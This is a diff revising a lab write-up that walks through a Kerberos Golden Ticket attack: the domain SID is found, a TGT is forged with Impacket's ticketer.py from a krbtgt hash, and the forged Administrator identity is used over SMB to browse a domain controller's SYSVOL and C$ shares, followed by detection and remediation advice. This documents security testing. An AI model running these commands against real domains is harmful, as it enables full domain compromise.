@@ -1514,7 +1514,7 @@ Demonstrate how an attacker who obtains the krbtgt account's NT hash through DCS
 I retrieved the domain SID directly from the Domain Controller using PowerShell:
 
 ```powershell
-(Get-ADDomain).DomainSID.Value
+Get-ADDomain | Select-Object DomainSID
 ```
 
 The output identified the domain SID:
@@ -1523,31 +1523,41 @@ The output identified the domain SID:
 S-1-5-21-3268813065-2088080013-3561977546
 ```
 
-The domain SID identifies the lab.local domain.
+I also verified the built-in Administrator account's SID:
 
-The built-in Administrator account has RID 500. Combining the domain SID with this RID identifies the domain Administrator account.
+```powershell
+Get-ADUser Administrator | Select-Object Name,Sid
+```
+
+The output showed:
+
+```text
+Administrator S-1-5-21-3268813065-2088080013-3561977546-500
+```
+
+The domain SID identifies the lab.local domain, while the final -500 represents the built-in Administrator account's RID.
+
+Combining the domain SID with RID 500 identifies the domain Administrator account.
 
 #### 2. Generating the Golden Ticket
 
-Using the krbtgt NT hash obtained through the previous DCSync attack, I used Impacket's ticketer to generate a forged Kerberos TGT representing the built-in Administrator account.
+Using the krbtgt NT hash obtained through the previous DCSync attack, I used Impacket's ticketer.py to generate a forged Kerberos TGT representing the built-in Administrator account.
 
 ```bash
-impacket-ticketer \
--nthash <KRBTGT_NT_HASH> \
+ticketer.py -nthash <KRBTGT_NT_HASH> \
 -domain-sid S-1-5-21-3268813065-2088080013-3561977546 \
 -domain lab.local \
--user-id 500 \
-Administrator
+-user-id 500 Administrator
 ```
 
 #### Command breakdown:
 
-- `impacket-ticketer`: Impacket tool used to create forged Kerberos tickets.
-- `-nthash`: Supplies the `krbtgt` NT hash obtained through DCSync.
-- `-domain-sid`: Specifies the domain SID.
-- `-domain`: Specifies the Active Directory domain.
-- `-user-id 500`: Specifies the RID of the built-in Administrator account.
-- `Administrator`: Specifies the identity represented by the forged ticket.
+- ticketer.py: Impacket tool used to create forged Kerberos tickets.
+- -nthash: Supplies the krbtgt NT hash obtained through DCSync.
+- -domain-sid: Specifies the domain SID.
+- -domain: Specifies the Active Directory domain.
+- -user-id 500: Specifies the RID of the built-in Administrator account.
+- Administrator: Specifies the identity represented by the forged ticket.
 
 The generated ticket was saved as Administrator.ccache.
 
@@ -1556,7 +1566,7 @@ The generated ticket was saved as Administrator.ccache.
 I selected the generated credential cache using the KRB5CCNAME environment variable:
 
 ```bash
-export KRB5CCNAME="$PWD/Administrator.ccache"
+export KRB5CCNAME=./Administrator.ccache
 ```
 
 This tells Kerberos tools which credential cache to use.
@@ -1587,6 +1597,8 @@ klist -e
 
 The forged TGT used RC4-HMAC (`arcfour-hmac`), while the previously obtained Arly tickets used AES256.
 
+This difference is useful when investigating unusual Kerberos encryption patterns.
+
 #### 4. Troubleshooting the Credential Cache
 
 The initial Administrator.ccache contained multiple tickets:
@@ -1615,15 +1627,16 @@ To resolve this, I created a separate working directory:
 
 ```bash
 mkdir -p ~/Golden-Ticket-Clean
-cd ~/Golden-Ticket-Clean
+cd ..
+cd Golden-Ticket-Clean
 ```
 
 #### Command breakdown:
 
-- `mkdir`: Creates a directory.
-- `-p`: Creates parent directories if necessary and avoids errors if the directory already exists.
-- `cd`: Changes the current working directory.
-- `~/Golden-Ticket-Clean`: Specifies the new directory inside the user's home directory.
+- mkdir: Creates a directory.
+- -p: Creates parent directories if necessary and avoids errors if the directory already exists.
+- cd: Changes the current working directory.
+- ~/Golden-Ticket-Clean: Specifies the new directory inside the user's home directory.
 
 I then unset the previous credential-cache selection:
 
@@ -1640,20 +1653,19 @@ I generated a fresh Golden Ticket in the new directory and selected its credenti
 I attempted to authenticate to the Domain Controller using Impacket's SMB client:
 
 ```bash
-impacket-smbclient -debug -k -no-pass \
+impacket-smbclient -k -no-pass \
 -target-ip 192.168.1.204 \
 lab.local/Administrator@WIN-Q659KV937IK.lab.local
 ```
 
 #### Command breakdown:
 
-- `impacket-smbclient`: Starts Impacket's SMB client.
-- `-debug`: Displays detailed debugging information.
-- `-k`: Uses Kerberos authentication.
-- `-no-pass`: Prevents the tool from prompting for a password.
-- `-target-ip 192.168.1.204`: Specifies the Domain Controller's IP address.
-- `lab.local/Administrator`: Specifies the domain and account being used.
-- `@WIN-Q659KV937IK.lab.local`: Specifies the target Domain Controller hostname.
+- impacket-smbclient: Starts Impacket's SMB client.
+- -k: Uses Kerberos authentication.
+- -no-pass: Prevents the tool from prompting for a password.
+- -target-ip 192.168.1.204: Specifies the Domain Controller's IP address.
+- lab.local/Administrator: Specifies the domain and account being used.
+- @WIN-Q659KV937IK.lab.local: Specifies the target Domain Controller hostname.
 
 The initial SMB attempt failed because the credential cache contained Arly's previous HTTP service ticket.
 
@@ -1669,17 +1681,43 @@ shares
 
 The command lists the SMB shares available on the remote server.
 
-Common Windows shares include:
+The server returned the following shares:
 
 | Share | Purpose |
 |---|---|
 | `ADMIN$` | Administrative share for the Windows directory. |
 | `C$` | Administrative share for the system drive. |
+| `Common` | Custom share configured in the lab. |
 | `IPC$` | Supports inter-process communication and named pipes. |
 | `SYSVOL` | Stores Group Policy data and domain scripts. |
 | `NETLOGON` | Stores domain logon scripts and related resources. |
 
-Administrative shares can expose sensitive system resources when accessed by an overly privileged identity.
+I then accessed the SYSVOL share:
+
+```text
+use SYSVOL
+ls
+```
+
+The directory listing showed a lab.local directory.
+
+I also accessed the C$ administrative share:
+
+```text
+use C$
+ls
+```
+
+The directory listing exposed directories and files on the Domain Controller's system drive.
+
+I further explored the Program Files directory:
+
+```text
+cd Program Files
+ls
+```
+
+This demonstrated successful access to and enumeration of the remote directory structure.
 
 No files were intentionally modified or deleted during this investigation.
 
@@ -1691,12 +1729,13 @@ The investigation confirmed:
 
 - Retrieval of the krbtgt NT hash through the previous DCSync attack.
 - Identification of the lab.local domain SID.
-- Use of Administrator RID 500 to construct the target identity.
+- Verification of the built-in Administrator account's RID 500.
 - Successful generation of a forged Golden Ticket.
 - Verification of the Administrator principal and TGT using klist.
 - Identification and resolution of a credential-cache conflict involving Arly's previous HTTP service ticket.
 - Successful Kerberos authentication to the Domain Controller's SMB service using the forged Administrator identity.
 - Enumeration of available SMB shares.
+- Successful access to and directory listing of the SYSVOL and C$ shares.
 
 #### Security Implications
 
@@ -1708,26 +1747,26 @@ Changing an individual user's password does not invalidate a compromised krbtgt 
 
 #### Remediation
 
-- Reset the `krbtgt` account password twice, allowing sufficient time for Active Directory replication between resets.
+- Reset the krbtgt account password twice, allowing sufficient time for Active Directory replication between resets.
 - Monitor unusual Kerberos authentication activity.
-- Investigate suspicious ticket lifetimes and encryption types.
-- Monitor Event ID `4768` for unusual TGT authentication activity.
+- Investigate suspicious ticket lifetimes, encryption types, and authentication patterns.
 - Monitor Event ID `4769` for unusual service-ticket requests.
-- Monitor Event ID `4624` for suspicious successful logons.
-- Monitor Event ID `4662` for suspicious directory replication activity, including DCSync.
+- Monitor Event ID `4624` for suspicious successful logons on domain resources.
+- Monitor Event ID `4662` for suspicious directory replication activity, with appropriate auditing configured.
+- Review Event ID `4768` alongside other Kerberos events when investigating unusual authentication activity. Forged TGT creation itself may occur offline and does not necessarily generate this event.
 - Restrict privileged access and protect Domain Controllers.
 - Regularly review privileged account memberships and directory permissions.
 
 #### Evidence
+
+#### Screenshots:
 
 - Evidence/Command-Output/09-dcsync-krbtgt.txt
 - Evidence/Command-Output/10-golden-ticket.txt
 - Evidence/Screenshots/17-Golden-Ticket/01-domain-sid.png
 - Evidence/Screenshots/17-Golden-Ticket/02-golden-ticket-generation.png
 - Evidence/Screenshots/17-Golden-Ticket/03-golden-ticket-klist.png
-- Evidence/Screenshots/17-Golden-Ticket/04-ticket-encryption-types.png
-- Evidence/Screenshots/17-Golden-Ticket/05-smb-authentication.png
-- Evidence/Screenshots/17-Golden-Ticket/06-smb-share-enumeration.png
+- Evidence/Screenshots/17-Golden-Ticket/04-smb-authentication.png
 
 ## 6. Conclusion
 
